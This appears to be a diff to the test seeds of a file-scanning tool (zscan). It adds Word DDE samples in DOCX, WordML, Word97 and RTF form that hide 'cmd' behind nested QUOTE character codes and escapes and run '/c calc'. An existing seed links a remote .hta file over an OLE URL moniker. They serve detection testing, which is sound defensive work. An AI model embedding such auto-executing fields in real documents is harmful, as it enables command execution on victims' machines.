@@ -12,15 +12,21 @@ from zscan.cli import main
 from zscan.scanner import Scanner
 from zscan.yara_engine import YaraEngine
 
-from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_cfb, build_elf, build_eml,
-                     build_jpeg, build_mbox, build_mp4, build_msg, build_png, build_ppt, build_tnef,
-                     composite_moniker, equation_native, equation_object, file_moniker, item_moniker, link_object,
-                     mail_message, make_tar, make_zip, moniker, msg_tree, object_stream, ole10_native, ole1_link,
-                     ole1_object, package_object, packed_like_pe, pdf_attachment, pdf_document, pdf_stream,
-                     rtf_object, url_moniker)
+from samples import (EICAR, NEW_MONIKER, PACKAGE_CLSID, STDOLELINK_CLSID, benign_pe, build_cfb, build_docx, build_elf,
+                     build_eml, build_jpeg, build_mbox, build_mp4, build_msg, build_png, build_ppt, build_tnef,
+                     build_word97, composite_moniker, equation_native, equation_object, field_runs, field_simple,
+                     file_moniker, item_moniker, link_object, mail_message, make_tar, make_zip, moniker, msg_tree,
+                     object_stream, ole10_native, ole1_link, ole1_object, package_object, packed_like_pe,
+                     pdf_attachment, pdf_document, pdf_stream, rtf_object, url_moniker)
 
 # An equation: a LINE holding a matrix of one cell and an embellished character.
 MTEF = bytes.fromhex("0301010300" "0a01" "050000000101000000" "0102836100" "00" "22837800" "0602" "00" "00" "00")
+
+# Word fields: a DDE field whose program comes from a nested QUOTE field, a field kept as one
+# element, and markup in comments and CDATA that is text.
+WORD_FIELDS = (field_runs("DDEAUTO ", field_runs("QUOTE 99 109 100", result="cmd"), ' "/c calc"', dirty=True)
+               + '<!-- <w:fldChar w:fldCharType="begin"/> --><w:r><w:instrText><![CDATA[<w:t>]]>&#68;&amp;'
+               + "</w:instrText></w:r>" + field_simple('DDE excel "C:\\\\a.xlsx"', result="x"))
 
 SEEDS = {
     "pe": benign_pe(),
@@ -65,6 +71,14 @@ SEEDS = {
     "rtf-links": rtf_object(ole1_object("OLE2Link", build_cfb(dict(link_object(url_moniker("http://192.0.2.1/a.hta"))),
                                                               root_clsid=STDOLELINK_CLSID)), "Word.Document.8")
                  + rtf_object(ole1_link("Excel.Sheet.8", "\\\\192.0.2.1\\s\\b.xls", "Sheet1")),
+    "docx-dde": build_docx(WORD_FIELDS),
+    "word-xml-dde": ('<?xml version="1.0"?><?mso-application progid="Word.Document"?><w:wordDocument xmlns:w="http://'
+                     'schemas.microsoft.com/office/word/2003/wordml"><w:body><w:p>' + WORD_FIELDS
+                     + "</w:p></w:body></w:wordDocument>").encode(),
+    "doc-dde": build_word97("a\x13DDEAUTO \x13QUOTE 99 109 100\x14cmd\x15", (' "/c calc"\x14x\x15 \x13PAGE\x141\x15', True),
+                            order=[1, 0]),
+    "rtf-dde": b"{\\rtf1\\ansi{\\field\\flddirty{\\*\\fldinst DDEAUTO {\\field{\\*\\fldinst QUOTE 99 109 100}{\\fldrslt cmd}}"
+               b" \"/c \\uc1\\u99?\\'61lc\"}{\\fldrslt {\\bin4 a}}b}}}}",
 }
 
 
